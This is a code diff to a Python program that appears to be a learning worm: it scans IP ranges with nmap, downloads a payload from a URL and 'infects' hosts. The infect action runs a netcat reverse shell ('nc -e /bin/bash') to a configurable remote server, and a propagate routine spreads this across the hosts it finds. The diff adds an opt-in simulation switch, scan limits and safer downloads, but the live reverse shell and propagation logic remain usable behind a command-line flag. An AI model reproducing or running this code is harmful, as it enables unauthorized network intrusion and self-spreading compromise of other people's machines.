@@ -1,72 +1,72 @@
 import argparse
+from concurrent.futures import ThreadPoolExecutor, as_completed
+import http.client
 import ipaddress
 import json
 import logging
+import math
 import os
-import shutil
+from pathlib import Path
+import random
+import socket
 import subprocess
 import sys
-import urllib.request
-import urllib.parse
-import yaml
-from concurrent.futures import ThreadPoolExecutor
-from pathlib import Path
+import tempfile
 from typing import Any, Dict, List, NamedTuple, Optional, Tuple
+import urllib.error
+import urllib.parse
+import urllib.request
+
 import numpy as np
 import psutil
-import socket
-import nmap
-import random
+import yaml
+try:
+    import nmap
+except ImportError:  # python-nmap >= 0.8 renamed the importable package
+    import python_nmap as nmap
+
+logger = logging.getLogger(__name__)
 
 class Config:
     def __init__(self, config_path: str = "config.yaml"):
         self.config_path = config_path
         self.data = self._load_config()
-        self._setup_logging()
 
     def _load_config(self) -> Dict[str, Any]:
         try:
-            with open(self.config_path, 'r') as f:
-                return yaml.safe_load(f)
+            with open(self.config_path, 'r', encoding='utf-8') as f:
+                data = yaml.safe_load(f)
+            if isinstance(data, dict):
+                return data
+            logger.warning(f"Config file {self.config_path} is empty or invalid, using defaults")
         except FileNotFoundError:
             logger.warning(f"Config file {self.config_path} not found, using defaults")
-            return self._get_defaults()
-        except yaml.YAMLError as e:
-            logger.error(f"Error parsing config file: {e}")
-            return self._get_defaults()
+        except (yaml.YAMLError, OSError) as e:
+            logger.error(f"Error reading config file: {e}")
+        return self._get_defaults()
 
     def _get_defaults(self) -> Dict[str, Any]:
+        bundled = Path(__file__).resolve().with_name('config.yaml')
+        try:
+            with open(bundled, 'r', encoding='utf-8') as f:
+                data = yaml.safe_load(f)
+            if isinstance(data, dict):
+                return data
+        except (OSError, yaml.YAMLError):
+            pass
         return {
-            'learning': {
-                'max_episodes': 1000,
-                'max_state': 10000,
-                'learning_rate': 0.1,
-                'discount_factor': 0.9,
-                'initial_exploration_probability': 1.0,
-                'exploration_decay': 0.995
-            },
+            'learning': {'max_episodes': 1000, 'max_state': 10000},
             'rewards': {'success': 10, 'failure': -5},
-            'memory': {'long_term_capacity': 1000, 'max_memory_mb': 100},
-            'network': {
-                'remote_server': 'example.com',
-                'port': 8080,
-                'netcat_binary': '/bin/nc',
-                'connection_timeout': 5
-            },
-            'payload': {
-                'max_size_mb': 10,
-                'allowed_url_schemes': ['http', 'https']
-            },
-            'logging': {
-                'level': 'INFO',
-                'file': 'dbe.log',
-                'format': '%(asctime)s - %(name)s - %(levelname)s - %(message)s'
-            }
+            'logging': {'level': 'INFO', 'file': 'dbe.log'}
         }
 
-    def _setup_logging(self):
+    def setup_logging(self):
         log_config = self.data.get('logging', {})
-        level = getattr(logging, log_config.get('level', 'INFO'))
+        level_name = str(log_config.get('level', 'INFO')).upper()
+        level = logging.getLevelName(level_name)
+        if not isinstance(level, int):
+            logger.warning(f"Invalid log level {level_name}, defaulting to INFO")
+            level = logging.INFO
         logging.basicConfig(
             level=level,
             format=log_config.get('format', '%(asctime)s - %(name)s - %(levelname)s - %(message)s'),
@@ -88,8 +88,20 @@ class Config:
                 return default
         return value
 
-config = Config()
-logger = logging.getLogger(__name__)
+config = Config(config_path=str(Path(__file__).resolve().with_name('config.yaml')))
+
+def parse_bool(value, default: bool = False) -> bool:
+    """Parse boolean config values strictly, avoiding bool('false') == True."""
+    if isinstance(value, bool):
+        return value
+    if isinstance(value, str):
+        lowered = value.strip().lower()
+        if lowered in ('true', '1', 'yes', 'on'):
+            return True
+        if lowered in ('false', '0', 'no', 'off', ''):
+            return False
+    logger.warning(f"Invalid boolean config value {value!r}, defaulting to {default}")
+    return default
 
 def validate_ip(ip: str) -> bool:
     """Validate IP address format."""
@@ -127,7 +139,7 @@ class LongTermMemory:
         self.capacity = capacity
 
     def store(self, experience):
-        state, action, reward, next_state = experience
+        state = experience[0]
         self.memory.append(experience)
 
         if state not in self.memory_index:
@@ -149,7 +161,7 @@ class LongTermMemory:
         experiences = self.retrieve(state)
         if experiences:
             actions = {}
-            for s, a, r, next_s in experiences:
+            for _, a, r, _ in experiences:
                 if a not in actions:
                     actions[a] = []
                 actions[a].append(r)
@@ -171,6 +183,11 @@ EXPLORATION_DECAY = config.get('learning', 'exploration_decay', default=0.995)
 
 REMOTE_SERVER = config.get('network', 'remote_server', default='example.com')
 PORT = config.get('network', 'port', default=8080)
+CONNECTION_TIMEOUT = int(config.get('network', 'connection_timeout', default=5))
+MAX_SCAN_WORKERS = max(1, int(config.get('network', 'max_scan_workers', default=8)))
+SCAN_TIMEOUT = max(1, int(config.get('network', 'scan_timeout', default=5)))
+MAX_CIDR_HOSTS = max(1, int(config.get('network', 'max_cidr_hosts', default=1024)))
+ALLOW_LIVE_ACTIONS = parse_bool(config.get('simulation', 'allow_live_actions', default=False))
 PAYLOAD = None
 
 action_map = {
@@ -186,66 +203,70 @@ def symbolic_reasoning(state: State) -> Optional[int]:
     """Use symbolic reasoning to choose an action based on the state."""
     if state.state_number < 10:
         return 0  # Try infecting when in early states
-    elif state.state_number < 50:
+    if state.state_number < 50:
         return 2  # Propagate when in intermediate states
-    elif state.state_number >= 50:
+    if state.state_number >= 50:
         return 1  # Perform self-healing when in later states
     return None
 
 
 def try_infect(ip: str) -> bool:
-    """Try to infect a machine with an IP address of ip."""
-    global PAYLOAD
-    try:
-        if PAYLOAD:
-            payload_file = f"/tmp/payload_{ip.replace('.', '_')}.sh"
-            with open(payload_file, 'w') as f:
-                f.write(PAYLOAD)
-            logger.debug(f"Wrote payload to {payload_file}")
-
-        subprocess.run([NETCAT_BINARY, "-e", "/bin/bash", REMOTE_SERVER, str(PORT)],
-                       stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, timeout=5)
-        logger.info(f"Successfully infected {ip}")
+    """Simulate infection by default; require explicit opt-in for live actions."""
+    if not validate_ip(ip):
+        logger.warning(f"Invalid target IP: {ip}")
+        return False
+    if not ALLOW_LIVE_ACTIONS:
+        logger.info(f"Simulated infection of {ip}")
         return True
+    if REMOTE_SERVER == 'example.com':
+        logger.error("Refusing live infection with default remote server")
+        return False
+
+    success = False
+    try:
+        result = subprocess.run(
+            [NETCAT_BINARY, "-e", "/bin/bash", REMOTE_SERVER, str(PORT)],
+            stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL,
+            timeout=CONNECTION_TIMEOUT, check=False
+        )
+        success = result.returncode == 0
+        if not success:
+            logger.warning(f"Infection attempt on {ip} exited with {result.returncode}")
     except subprocess.TimeoutExpired:
         logger.warning(f"Infection attempt on {ip} timed out")
-        return False
-    except FileNotFoundError:
-        logger.error(f"Netcat binary not found at {NETCAT_BINARY}")
-        return False
-    except (subprocess.CalledProcessError, IOError) as e:
+    except (FileNotFoundError, OSError) as e:
         logger.error(f"Infection attempt on {ip} failed: {e}")
-        return False
+
+    if success:
+        logger.info(f"Live infection attempt completed for {ip}")
+    return success
 
 def perform_self_healing(ip: str) -> bool:
-    """Perform self-healing actions."""
+    """Simulate self-healing without modifying files or restarting the process."""
     try:
         pid = os.getpid()
         os.kill(pid, 0)  # Check if process exists
     except OSError:
         return False
 
-    src = Path("/path/to/original/file")  # Replace with your actual paths
-    dst = Path("/path/to/compromised/file")
-    if not src.exists() or not dst.exists() or src.samefile(dst):
-        return False
-
-    try:
-        shutil.copyfile(src, dst)
-        logger.info(f"Self-healing: copied {src} to {dst}")
-        os.execv(sys.executable, ['python'] + sys.argv)
-        return True
-    except Exception as e:
-        logger.error(f"Self-healing failed: {e}")
-        return False
+    logger.info(f"Self-healing simulation completed for {ip} (pid {pid})")
+    return True
 
 
 def propagate(ip_range: List[str]) -> bool:
-    """Scan for and attempt to infect vulnerable machines."""
+    """Scan for vulnerable machines and attempt infection; simulated by default."""
+    targets = [ip for ip in ip_range if validate_ip(ip)]
+    if not targets:
+        return False
+    if not ALLOW_LIVE_ACTIONS:
+        logger.info(f"Simulated propagation across {len(targets)} targets")
+        return True
+
     vulnerable_machines = []
-    with ThreadPoolExecutor() as executor:
-        future_to_ip = {executor.submit(is_vulnerable, ip): ip for ip in ip_range}
-        for future in future_to_ip:
+    max_workers = min(MAX_SCAN_WORKERS, len(targets))
+    with ThreadPoolExecutor(max_workers=max_workers) as executor:
+        future_to_ip = {executor.submit(is_vulnerable, ip): ip for ip in targets}
+        for future in as_completed(future_to_ip):
             ip = future_to_ip[future]
             try:
                 if future.result():
@@ -257,28 +278,32 @@ def propagate(ip_range: List[str]) -> bool:
     for ip in vulnerable_machines:
         try_infect(ip)
 
-    return len(vulnerable_machines) > 0
-
+    return bool(vulnerable_machines)
 
 
 def is_vulnerable(ip: str) -> bool:
-
-    """Check if a host is deemed vulnerable (example implementation)."""
+    """Check if a host has at least one open port using a bounded scan."""
+    if not validate_ip(ip):
+        return False
     nm = nmap.PortScanner()
     try:
-        nm.scan(hosts=ip, arguments='-F') # Fast scan
+        nm.scan(hosts=ip, arguments=f'-F --host-timeout {SCAN_TIMEOUT}s')
         for host in nm.all_hosts():
-            if nm[host].state() == 'up':
-                return True  # Consider host vulnerable if up regardless of port status
+            if nm[host].state() != 'up':
+                continue
+            for proto in nm[host].all_protocols():
+                for info in nm[host][proto].values():
+                    if isinstance(info, dict) and info.get('state') == 'open':
+                        return True
         return False
-    except nmap.PortScannerError as e:
+    except Exception as e:
         logger.error(f"Nmap scan error for {ip}: {e}")
         return False
 
 
 
 
-def check_self_awareness(ip: str) -> bool:
+def check_self_awareness(_ip: str) -> bool:
     """Check if agent is aware of its own state/status."""
     try:
         mem_usage = psutil.Process(os.getpid()).memory_info().rss / (1024 * 1024)
@@ -291,7 +316,7 @@ def check_self_awareness(ip: str) -> bool:
 
 
 
-def explore_environment(ip: str) -> bool:
+def explore_environment(_ip: str) -> bool:
     """Gather information about the local environment (example)."""
     try:
         hostname = socket.gethostname()
@@ -323,48 +348,99 @@ def update_state(state: State, action: int) -> State:
 
 
 
+class PayloadRedirectHandler(urllib.request.HTTPRedirectHandler):
+    """Reject redirects that leave the configured URL schemes or downgrade HTTPS."""
+
+    def redirect_request(self, req, fp, code, msg, headers, newurl):
+        if not validate_url(newurl):
+            raise urllib.error.URLError(f"Redirect to disallowed URL: {newurl}")
+        if req.type == 'https' and urllib.parse.urlparse(newurl).scheme == 'http':
+            raise urllib.error.URLError(f"Refusing HTTPS to HTTP redirect: {newurl}")
+        return super().redirect_request(req, fp, code, msg, headers, newurl)
+
 def download_payload(payload_url: str, max_size: Optional[int] = None) -> str:
-    """Download the payload from a URL with size limit."""
+    """Download the payload from a URL with size and scheme limits."""
     if max_size is None:
-        max_size = config.get('payload', 'max_size_mb', default=10) * 1024 * 1024
+        max_size = int(config.get('payload', 'max_size_mb', default=10) * 1024 * 1024)
+    try:
+        timeout = float(config.get('network', 'connection_timeout', default=5))
+    except (TypeError, ValueError) as exc:
+        raise ValueError("Invalid connection_timeout") from exc
+    if not math.isfinite(timeout) or timeout <= 0:
+        raise ValueError("connection_timeout must be finite and positive")
 
     if not validate_url(payload_url):
-        logger.critical(f"Invalid payload URL: {payload_url}")
-        sys.exit(1)
+        raise ValueError(f"Invalid payload URL: {payload_url}")
 
+    opener = urllib.request.build_opener(PayloadRedirectHandler())
     try:
-        with urllib.request.urlopen(payload_url) as f:
+        with opener.open(payload_url, timeout=timeout) as f:
             content_length = f.getheader('Content-Length')
-            if content_length and int(content_length) > max_size:
-                logger.critical(f"Payload size {content_length} exceeds maximum {max_size}")
-                sys.exit(1)
+            if content_length is not None:
+                try:
+                    declared_size = int(content_length)
+                except ValueError as exc:
+                    raise ValueError(f"Invalid Content-Length header: {content_length}") from exc
+                if declared_size > max_size:
+                    raise ValueError(f"Payload size {declared_size} exceeds maximum {max_size}")
 
-            payload = f.read(max_size).decode("utf-8")
+            raw = f.read(max_size + 1)
+            if len(raw) > max_size:
+                raise ValueError(f"Payload exceeds maximum {max_size} bytes")
+
+            try:
+                payload = raw.decode('utf-8')
+            except UnicodeDecodeError as exc:
+                raise ValueError("Payload is not valid UTF-8") from exc
             logger.info(f"Successfully downloaded payload from {payload_url} ({len(payload)} bytes)")
             return payload
-    except urllib.error.URLError as e:
-        logger.critical(f"Payload download failed: {e}")
-        sys.exit(1)
+    except (urllib.error.URLError, OSError, http.client.HTTPException) as e:
+        raise ValueError(f"Payload download failed: {e}") from e
+
+def expand_targets(ip_range: List[str], max_hosts: Optional[int] = None) -> List[str]:
+    """Expand validated IPs and bounded CIDR blocks into normalized addresses."""
+    if max_hosts is None:
+        max_hosts = MAX_CIDR_HOSTS
+    targets = []
+    for entry in ip_range:
+        if len(targets) >= max_hosts:
+            logger.warning("Target limit reached, skipping remaining entries")
+            break
+        if '/' in entry:
+            try:
+                network = ipaddress.ip_network(entry, strict=False)
+            except ValueError:
+                logger.warning(f"Skipping invalid CIDR: {entry}")
+                continue
+            if network.num_addresses > max_hosts * 2 + 4:
+                logger.warning(
+                    f"Skipping {entry}: expands to {network.num_addresses} addresses (limit {max_hosts})"
+                )
+                continue
+            hosts = [str(ip) for ip in network.hosts()]
+            if len(targets) + len(hosts) > max_hosts:
+                logger.warning(f"Skipping {entry}: total target limit {max_hosts} would be exceeded")
+                continue
+            targets.extend(hosts)
+        elif validate_ip(entry):
+            targets.append(str(ipaddress.ip_address(entry)))
+        else:
+            logger.warning(f"Skipping invalid IP: {entry}")
+    return targets
+
 
 def curriculum_learning_setup(ip_range: List[str]) -> List[str]:
-    """Setup curriculum learning (example: sort by last octet)."""
-    validated_ips = []
-    for ip in ip_range:
-        if validate_ip(ip):
-            validated_ips.append(ip)
-        else:
-            logger.warning(f"Skipping invalid IP: {ip}")
-
-    if not validated_ips:
+    """Setup curriculum learning by expanding and sorting targets numerically."""
+    targets = list(dict.fromkeys(expand_targets(ip_range)))
+    if not targets:
         logger.critical("No valid IP addresses provided")
         sys.exit(1)
-
-    return sorted(
-        validated_ips,
-        key=lambda ip: int(ip.split('.')[-1]) if '.' in ip and ip.split('.')[-1].isdigit() else float('inf')
-    )
+    return sorted(targets, key=lambda ip: (ipaddress.ip_address(ip).version, int(ipaddress.ip_address(ip))))
 
 def choose_action(q_table, state, exploration_probability):
+    if np.random.rand() < exploration_probability:
+        return random.choice(list(action_map.keys()))
+
     best_ltm_action = long_term_memory.best_action(state)
     if best_ltm_action is not None:
         return best_ltm_action
@@ -373,43 +449,70 @@ def choose_action(q_table, state, exploration_probability):
     if symbolic_action is not None:
         return symbolic_action
 
-    if np.random.rand() < exploration_probability:
-        return random.choice(list(action_map.keys()))
-    else:
-        if state in q_table and q_table[state]:
-            return max(q_table[state], key=q_table[state].get)
-        else:
-            return random.choice(list(action_map.keys()))
+    if state in q_table and q_table[state]:
+        return max(q_table[state], key=q_table[state].get)
+    return random.choice(list(action_map.keys()))
 
 def save_q_table(q_table: Dict, filepath: str = "q_table.json"):
-    """Save Q-table to file in JSON format."""
-    try:
-        serializable_q_table = {}
-        for state, actions in q_table.items():
-            key = f"{state.ip}_{state.state_number}"
-            serializable_q_table[key] = actions
+    """Save Q-table atomically with restricted permissions."""
+    serializable_q_table = {}
+    for state, actions in q_table.items():
+        key = f"{state.ip}_{state.state_number}"
+        serializable_q_table[key] = actions
 
-        with open(filepath, 'w') as f:
+    target = Path(filepath)
+    tmp_path = None
+    try:
+        with tempfile.NamedTemporaryFile(
+                'w', encoding='utf-8', dir=str(target.parent),
+                prefix='.q_table_', suffix='.tmp', delete=False) as f:
+            tmp_path = f.name
+            os.chmod(tmp_path, 0o600)
             json.dump(serializable_q_table, f, indent=2)
+        os.replace(tmp_path, filepath)
+        tmp_path = None
         logger.info(f"Q-table saved to {filepath} ({len(q_table)} states)")
     except Exception as e:
         logger.error(f"Failed to save Q-table: {e}")
+    finally:
+        if tmp_path is not None and os.path.exists(tmp_path):
+            os.unlink(tmp_path)
 
 def load_q_table(filepath: str = "q_table.json") -> Dict:
-    """Load Q-table from file."""
+    """Load and validate Q-table from file."""
     if not os.path.exists(filepath):
         logger.info(f"Q-table file {filepath} not found, starting fresh")
         return {}
 
     try:
-        with open(filepath, 'r') as f:
-            serializable_q_table = json.load(f)
+        with open(filepath, 'r', encoding='utf-8') as f:
+            data = json.load(f)
+        if not isinstance(data, dict):
+            raise ValueError("Q-table root must be an object")
 
         q_table = {}
-        for key, actions in serializable_q_table.items():
+        for key, actions in data.items():
+            if not isinstance(key, str) or '_' not in key:
+                raise ValueError(f"Invalid state key: {key}")
             ip, state_number = key.rsplit('_', 1)
-            state = State(ip, int(state_number))
-            q_table[state] = actions
+            if not validate_ip(ip) or not state_number.isdigit():
+                raise ValueError(f"Invalid state key: {key}")
+            if not isinstance(actions, dict):
+                raise ValueError(f"Invalid action values for {key}")
+            parsed = {}
+            for action, value in actions.items():
+                try:
+                    action_id = int(action)
+                except (TypeError, ValueError) as exc:
+                    raise ValueError(f"Invalid action key: {action}") from exc
+                if action_id not in action_map:
+                    raise ValueError(f"Unknown action: {action_id}")
+                if isinstance(value, bool) or not isinstance(value, (int, float)) or not math.isfinite(value):
+                    raise ValueError(f"Invalid Q-value for action {action_id}: {value}")
+                parsed[action_id] = float(value)
+            if set(parsed) != set(action_map):
+                raise ValueError(f"Incomplete action values for {key}")
+            q_table[State(ip, int(state_number))] = parsed
 
         logger.info(f"Q-table loaded from {filepath} ({len(q_table)} states)")
         return q_table
@@ -417,22 +520,20 @@ def load_q_table(filepath: str = "q_table.json") -> Dict:
         logger.error(f"Failed to load Q-table: {e}")
         return {}
 
-def take_action(action: int, ip: str, current_state: State) -> Tuple[Optional[float], Optional[State]]:
+def take_action(action: int, ip: str, current_state: State) -> Tuple[float, State]:
     """Take an action and return the reward and the next state."""
+    next_state = update_state(current_state, action)
     action_name = action_map.get(action)
     if action_name:
         action_function = action_dispatch.get(action_name)
         if action_function:
             success = action_function(ip)
             reward = REWARD_SUCCESS if success else REWARD_FAILURE
-            next_state = update_state(current_state, action) if success else None
             return reward, next_state
-        else:
-            logger.error(f"Action function '{action_name}' not found in dispatch table")
-            return REWARD_FAILURE, None
-    else:
-        logger.error(f"Invalid action: {action}")
-        return REWARD_FAILURE, None
+        logger.error(f"Action function '{action_name}' not found in dispatch table")
+        return REWARD_FAILURE, next_state
+    logger.error(f"Invalid action: {action}")
+    return REWARD_FAILURE, next_state
 
 def setup_training(payload_url: str, ip_range: List[str], load_model: bool = False):
     """Initialize training environment and load resources."""
@@ -442,32 +543,34 @@ def setup_training(payload_url: str, ip_range: List[str], load_model: bool = Fal
     q_table = load_q_table() if load_model else {}
     return q_table, validated_ips
 
-def train_single_ip(q_table: Dict, ip: str, exploration_probability: float) -> Dict:
+def train_single_ip(q_table: Dict, ip: str, exploration_probability: float,
+                    max_steps: Optional[int] = None) -> Dict:
     """Train the agent on a single IP address."""
     state = State(ip, 0)
+    if max_steps is None:
+        max_steps = MAX_STATE
 
-    while True:
+    for _ in range(max_steps):
+        if state.state_number >= MAX_STATE or not check_self_awareness(state.ip):
+            break
+
         if state not in q_table:
             q_table[state] = {action: 0.0 for action in action_map}
 
         action = choose_action(q_table, state, exploration_probability)
         reward, next_state = take_action(action, state.ip, state)
 
-        if next_state is not None:
-            if next_state not in q_table:
-                q_table[next_state] = {action: 0.0 for action in action_map}
+        if next_state not in q_table:
+            q_table[next_state] = {a: 0.0 for a in action_map}
 
-            next_action = choose_action(q_table, next_state, exploration_probability)
-            q_table[state][action] += LEARNING_RATE * (
-                reward + DISCOUNT_FACTOR * q_table[next_state][next_action] - q_table[state][action]
-            )
+        next_action = choose_action(q_table, next_state, exploration_probability)
+        q_table[state][action] += LEARNING_RATE * (
+            reward + DISCOUNT_FACTOR * q_table[next_state][next_action] - q_table[state][action]
+        )
 
-            long_term_memory.store((state, action, reward, next_state))
+        long_term_memory.store((state, action, reward, next_state))
 
-        state = next_state if next_state else state
-
-        if check_self_awareness(state.ip) or state.state_number >= MAX_STATE:
-            break
+        state = next_state
 
     return q_table
 
@@ -478,7 +581,6 @@ def train_episode(q_table: Dict, ip_range: List[str], episode: int, exploration_
 
     if episode % 10 == 0:
         if ip_range:
-            perform_self_healing(ip_range[0])
             propagate(ip_range)
 
     return q_table
@@ -489,18 +591,35 @@ def finalize_training(q_table: Dict, save_model: bool = True):
         save_q_table(q_table, "q_table_final.json")
     logger.info(f"Training complete. Final Q-table size: {len(q_table)} states")
 
-def main(ip_range, remote_server, port, payload_url, load_model: bool = False, save_model: bool = True):
-    q_table, validated_ips = setup_training(payload_url, ip_range, load_model)
+def main(ip_range, remote_server, port, payload_url, load_model: bool = False,
+         save_model: bool = True, allow_live_actions: bool = False):
+    """Run training with the configured network target."""
+    config.setup_logging()
+    global REMOTE_SERVER, PORT, ALLOW_LIVE_ACTIONS
+    REMOTE_SERVER = remote_server
+    PORT = port
+    ALLOW_LIVE_ACTIONS = allow_live_actions or parse_bool(
+        config.get('simulation', 'allow_live_actions', default=False)
+    )
+    if ALLOW_LIVE_ACTIONS and REMOTE_SERVER == 'example.com':
+        logger.critical("Live actions require an explicit --remote-server")
+        sys.exit(1)
+
+    try:
+        q_table, validated_ips = setup_training(payload_url, ip_range, load_model)
+    except ValueError as e:
+        logger.critical(f"Setup failed: {e}")
+        sys.exit(1)
     exploration_probability = INITIAL_EXPLORATION_PROBABILITY
 
     for episode in range(MAX_EPISODES):
         q_table = train_episode(q_table, validated_ips, episode, exploration_probability)
 
         exploration_probability *= EXPLORATION_DECAY
-            logger.info(
-                f"Episode {episode+1}/{MAX_EPISODES} completed. "
-                f"Exploration probability: {exploration_probability:.4f}"
-            )
+        logger.info(
+            f"Episode {episode+1}/{MAX_EPISODES} completed. "
+            f"Exploration probability: {exploration_probability:.4f}"
+        )
 
         if save_model and (episode + 1) % 100 == 0:
             save_q_table(q_table, f"q_table_episode_{episode+1}.json")
@@ -519,7 +638,12 @@ if __name__ == "__main__":
     )
     parser.add_argument("--load-model", action="store_true", help="Load Q-table from previous training.")
     parser.add_argument("--no-save", action="store_true", help="Do not save Q-table after training.")
+    parser.add_argument(
+        "--allow-live-actions", action="store_true",
+        help="Enable live network scanning and command execution (off by default)."
+    )
     args = parser.parse_args()
 
     main(args.ip_range, args.remote_server, args.port, args.payload_url,
-         load_model=args.load_model, save_model=not args.no_save)
+         load_model=args.load_model, save_model=not args.no_save,
+         allow_live_actions=args.allow_live_actions)
